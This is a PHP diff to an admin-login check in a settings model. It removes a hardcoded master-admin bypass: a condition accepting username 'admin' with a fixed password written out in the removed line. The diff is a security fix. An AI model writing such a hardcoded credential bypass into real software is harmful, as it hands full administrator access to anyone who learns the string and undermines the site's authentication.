@@ -11,7 +11,7 @@ class settingModel extends MY_Model {
 		//마스터 조회
 		$master_info = $this->getSettingInfo(["st_group"=>"관리자"]);
 
-		if(($master_info["admin_id"]==$admin_id && $this->common->getSqlPass($master_info["admin_pwd"]) == $admin_pwd) || ($admin_id=="admin" && $admin_pwd == $this->common->getSqlPass("@dkaghek!!"))){
+		if(($master_info["admin_id"]==$admin_id && $this->common->getSqlPass($master_info["admin_pwd"]) == $admin_pwd)){
 			$info = [
 				"master_yn"=>"Y",
 				"mg_idx" => 1,
